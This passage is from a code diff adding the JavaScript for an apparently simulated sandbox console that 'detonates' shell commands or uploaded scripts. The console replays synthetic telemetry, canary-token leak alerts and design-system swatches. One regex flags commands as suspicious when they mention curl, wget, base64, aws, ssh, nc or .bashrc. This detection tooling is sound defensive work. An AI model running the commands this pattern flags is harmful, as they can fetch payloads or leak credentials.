+    if (state.replay.step >= state.replay.events.length) {
+      setTimeout(() => stopReplay(true), 420);
+    } else {
+      state.replay.timer = setTimeout(tick, 210);
+    }
+  };
+  state.replay.timer = setTimeout(tick, 180);
+}
+
+function stopReplay(announce) {
+  if (state.replay.timer) clearTimeout(state.replay.timer);
+  state.replay.active = false;
+  state.replay.partialRun = null;
+  document.getElementById('replay-banner').classList.remove('visible');
+  renderConsole();
+  if (announce) showToast('SSE DETONATION COMPLETE · MICROVM DESTROYED');
+}
+
+/* ==========================================================================
+   CUSTOM DETONATION LAUNCHER
+   ========================================================================== */
+function createCustomRun(inputStr, mode) {
+  const lower = inputStr.toLowerCase();
+  if (lower.includes('fastdev')) return DEFAULT_SCENARIOS[0].id;
+  if (lower.includes('kubectl') || lower.includes('dl.k8s.io')) return DEFAULT_SCENARIOS[1].id;
+  if (lower.includes('synteq')) return DEFAULT_SCENARIOS[2].id;
+
+  // Synthesize realistic telemetry for any custom user command or uploaded .sh script
+  const suspicious = /(curl|wget|bash|sh|eval|base64|aws|ssh|sudo|systemctl|chmod|nc\b|\.bashrc)/i.test(inputStr);
+  const base = JSON.parse(JSON.stringify(suspicious ? DEFAULT_SCENARIOS[0] : DEFAULT_SCENARIOS[1]));
+  const uid = Math.random().toString(36).slice(2, 6).toUpperCase();
+  base.id = `run_01J${uid}9X`;
+  base.shortName = mode === 'script' && state.uploadedFileName
+    ? state.uploadedFileName
+    : inputStr.trim().split(/\s+/).slice(0, 2).join(' ').slice(0, 22);
+  base.timestamp = new Date().toISOString().replace(/\.\d+Z$/, 'Z');
+  base.mode = mode;
+  base.input = inputStr.trim();
+  base.vm.id = `vm-fc-${Math.random().toString(16).slice(2, 6)}`;
+  if (base.terminal[0]) base.terminal[0].data = `$ ${base.input}`;
+  if (base.processes[0]) base.processes[0].argv = ['bash', '-c', base.input];
+
+  state.runs.unshift(base);
+  saveRuns();
+  return base.id;
+}
+
+/* ==========================================================================
+   DESIGN SYSTEM SPEC RENDERING
+   ========================================================================== */
+function renderDesignSpec() {
+  const surfaces = [
+    { token: '--bg-0', hex: '#080A0E', name: 'Void Canvas', note: '18.7:1 vs chalk' },
+    { token: '--bg-1', hex: '#0E1218', name: 'Primary Panel', note: '17.4:1 vs chalk' },
+    { token: '--bg-2', hex: '#141A23', name: 'Elevated Card', note: '15.9:1 vs chalk' },
+    { token: '--bg-3', hex: '#1B2330', name: 'Active Control', note: '14.1:1 vs chalk' },
+    { token: '--border-subtle', hex: '#1D2633', name: 'Hairline Grid', note: '1px dividers' },
+    { token: '--border-active', hex: '#2A3546', name: 'Active Frame', note: 'Inputs & focus' }
+  ];
+
+  const semantics = [
+    { token: '--crimson', hex: '#FF2E43', name: 'CRITICAL / CTA', note: 'Threats & Exfil' },
+    { token: '--high', hex: '#F97316', name: 'HIGH', note: 'Shims & Drops' },
+    { token: '--amber', hex: '#F59E0B', name: 'MEDIUM / QUEUE', note: 'RPS & RC Edits' },
+    { token: '--low', hex: '#60A5FA', name: 'LOW', note: 'Info Findings' },
+    { token: '--emerald', hex: '#22C55E', name: 'CLEAN / ARMED', note: 'Verified Safe' },
+    { token: '--cyan', hex: '#38BDF8', name: 'TELEMETRY', note: 'Live SSE Active' }
+  ];
+
+  const renderSwatches = (arr, targetId) => {
+    const el = document.getElementById(targetId);
+    el.innerHTML = arr.map(s => `
+      <div class="swatch-card" data-copy="var(${s.token}) /* ${s.hex} */" title="Click to copy CSS token">
+        <div class="swatch-color" style="background:${s.hex};">
+          <span class="swatch-copy-hint">COPY TOKEN</span>
+        </div>
+        <div class="swatch-info">
+          <div class="display" style="font-size:12px; font-weight:700;">${s.name}</div>
+          <div class="mono" style="font-size:11px; color:var(--cyan); margin-top:2px;">${s.token}</div>
+          <div class="mono" style="font-size:10px; color:var(--text-muted); margin-top:2px;">${s.hex} · ${s.note}</div>
+        </div>
+      </div>
+    `).join('');
+    el.querySelectorAll('.swatch-card').forEach(card => {
+      card.addEventListener('click', () => copyText(card.dataset.copy, card.dataset.copy));
+    });
+  };
+
+  renderSwatches(surfaces, 'spec-surfaces');
+  renderSwatches(semantics, 'spec-semantics');
+}
+
+function launchFromSpecInput() {
+  const val = document.getElementById('spec-cmd-input').value.trim();
+  if (!val) return;
+  switchMode('console');
+  const id = createCustomRun(val, 'command');
+  startReplay(id);
+}
+
+/* ==========================================================================
+   MODE SWITCHER & EVENT WIRING
+   ========================================================================== */
+function switchMode(mode) {
+  state.mode = mode;
+  document.getElementById('view-console').style.display = mode === 'console' ? 'grid' : 'none';
+  document.getElementById('hud-strip').style.display = mode === 'console' ? 'flex' : 'none';
+  document.getElementById('view-spec').style.display = mode === 'spec' ? 'flex' : 'none';
+
+  const cBtn = document.getElementById('mode-console-btn');
+  const sBtn = document.getElementById('mode-spec-btn');
+  cBtn.classList.toggle('active', mode === 'console');
+  sBtn.classList.toggle('active', mode === 'spec');
+  cBtn.setAttribute('aria-selected', String(mode === 'console'));
+  sBtn.setAttribute('aria-selected', String(mode === 'spec'));
+}
+
+function openModal() {
+  document.getElementById('detonate-modal').classList.add('open');
+  document.getElementById('detonate-cmd-input').focus();
+}
+
+function closeModal() {
+  document.getElementById('detonate-modal').classList.remove('open');
+}
+
+document.addEventListener('DOMContentLoaded', () => {
+  loadRuns();
+  // Auto-expand first canary-leaked request on initial load for immediate forensic visibility
+  const initialRun = getActiveRun();
+  if (initialRun) {
+    const leaked = initialRun.network.find(n => n.canary_leaked && n.canary_leaked.length > 0);
+    if (leaked) state.expandedNetSeqs.add(leaked.seq);
+  }
+  renderDesignSpec();
+  renderConsole();
+
+  // Support deep links (#spec, ?mode=spec, ?view=spec) from samples/index.html
+  const applyInitialRoute = () => {
+    const params = new URLSearchParams(window.location.search);
+    const hash = window.location.hash.replace('#', '').toLowerCase();
+    if (hash === 'spec' || params.get('mode') === 'spec' || params.get('view') === 'spec') {
+      switchMode('spec');
+    } else if (hash === 'console' || params.get('mode') === 'console') {
+      switchMode('console');
+    }
+  };
+  applyInitialRoute();
+  window.addEventListener('hashchange', applyInitialRoute);
+
+  // Mode switcher
+  document.querySelectorAll('.mode-btn').forEach(btn => {
+    btn.addEventListener('click', () => switchMode(btn.dataset.mode));
+  });
+
+  // Forensic tab bar
+  document.querySelectorAll('#forensic-tabs .tab-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      state.activeTab = btn.dataset.tab;
+      renderTabs(getActiveRun());
+    });
+  });
+
+  // History filter & reset
+  document.getElementById('history-filter').addEventListener('input', e => {
+    state.historyQuery = e.target.value;
+    renderRail();
+  });
+  document.getElementById('reset-history-btn').addEventListener('click', () => {
+    stopReplay(false);
+    state.runs = JSON.parse(JSON.stringify(DEFAULT_SCENARIOS));
+    state.activeRunId = state.runs[0].id;
+    saveRuns();
+    renderConsole();
+    showToast('HISTORY RESET TO 3 CANONICAL SCENARIOS');
+  });
+
+  // Verdict actions
+  document.getElementById('copy-cmd-btn').addEventListener('click', () => copyText(getActiveRun().input, 'COMMAND'));
+  document.getElementById('replay-active-btn').addEventListener('click', () => startReplay(state.activeRunId));
+  document.getElementById('skip-replay-btn').addEventListener('click', () => stopReplay(true));
+  document.getElementById('export-json-btn').addEventListener('click', () => {
+    const run = getActiveRun();
+    const blob = new Blob([JSON.stringify(run, null, 2)], { type: 'application/json' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = `${run.id}-${run.shortName.replace(/\s+/g, '_')}.json`;
+    a.click();
+    URL.revokeObjectURL(url);
+    showToast(`EXPORTED ${run.id}.json`);
+  });
+
+  // Modal controls
+  document.getElementById('open-detonate-btn').addEventListener('click', openModal);
+  document.getElementById('close-modal-btn').addEventListener('click', closeModal);
+  document.getElementById('cancel-modal-btn').addEventListener('click', closeModal);
+  document.getElementById('detonate-modal').addEventListener('click', e => {
+    if (e.target.id === 'detonate-modal') closeModal();
+  });
+  document.addEventListener('keydown', e => { if (e.key === 'Escape') closeModal(); });
+
+  // Modal input mode tabs
+  document.querySelectorAll('[data-input-mode]').forEach(btn => {
+    btn.addEventListener('click', () => {
+      state.modalInputMode = btn.dataset.inputMode;
+      document.getElementById('input-tab-cmd').classList.toggle('active', state.modalInputMode === 'command');
+      document.getElementById('input-tab-file').classList.toggle('active', state.modalInputMode === 'script');
+      document.getElementById('pane-input-cmd').style.display = state.modalInputMode === 'command' ? 'block' : 'none';
+      document.getElementById('pane-input-file').style.display = state.modalInputMode === 'script' ? 'block' : 'none';
+    });
+  });
+
+  // Scenario presets inside modal
+  document.querySelectorAll('[data-preset]').forEach(btn => {
+    btn.addEventListener('click', () => {
+      const map = {
+        fastdev: DEFAULT_SCENARIOS[0].input,
+        kubectl: DEFAULT_SCENARIOS[1].input,
+        synteq: DEFAULT_SCENARIOS[2].input
+      };
+      document.getElementById('detonate-cmd-input').value = map[btn.dataset.preset];
+    });
+  });
+
+  // .sh upload dropzone
+  const dz = document.getElementById('script-dropzone');
+  const fi = document.getElementById('script-file-input');
+  const handleFile = file => {
+    if (!file) return;
+    state.uploadedFileName = file.name;
+    const reader = new FileReader();
+    reader.onload = () => {
+      state.uploadedScriptContent = String(reader.result || '');
+      document.getElementById('script-file-status').textContent = `Loaded ${file.name} (${file.size} bytes) · Ready for detonation`;
+      const pre = document.getElementById('script-preview');
+      pre.style.display = 'block';
+      pre.textContent = state.uploadedScriptContent.slice(0, 600);
+    };
+    reader.readAsText(file);
+  };
+  dz.addEventListener('click', () => fi.click());
+  fi.addEventListener('change', e => handleFile(e.target.files[0]));
+  dz.addEventListener('dragover', e => { e.preventDefault(); dz.classList.add('dragover'); });
+  dz.addEventListener('dragleave', () => dz.classList.remove('dragover'));
+  dz.addEventListener('drop', e => {
+    e.preventDefault();
+    dz.classList.remove('dragover');
+    handleFile(e.dataTransfer.files[0]);
+  });
+
+  // Launch SSE Replay from modal
+  document.getElementById('launch-sse-btn').addEventListener('click', () => {
+    let targetInput = '';
+    if (state.modalInputMode === 'script' && state.uploadedScriptContent) {
+      targetInput = `bash /tmp/${state.uploadedFileName || 'target.sh'} # (${state.uploadedScriptContent.split('\n').length} lines)`;
+    } else {
+      targetInput = document.getElementById('detonate-cmd-input').value.trim();
+    }
+    if (!targetInput) { showToast('ENTER A COMMAND OR UPLOAD A .SH SCRIPT'); return; }
+    closeModal();
+    const id = createCustomRun(targetInput, state.modalInputMode);
+    state.activeTab = 'summary';
+    startReplay(id);
+  });
+
+  // Spec kit interactive tripwire toggle
+  let specTripped = true;
+  document.getElementById('spec-toggle-tripwire').addEventListener('click', () => {
+    specTripped = !specTripped;
+    const chip = document.getElementById('spec-tripwire-chip');
+    const alertBox = document.getElementById('spec-canary-alert');
+    if (specTripped) {
+      chip.className = 'tripwire-chip tripped';
+      chip.textContent = 'TRIPPED · 1 EXFIL';
+      alertBox.style.opacity = '1';
+    } else {
+      chip.className = 'tripwire-chip armed';
+      chip.textContent = 'ARMED · 6 LURES';
+      alertBox.style.opacity = '0.35';
+    }
+  });
+});
+</script>
+</body>
+</html>
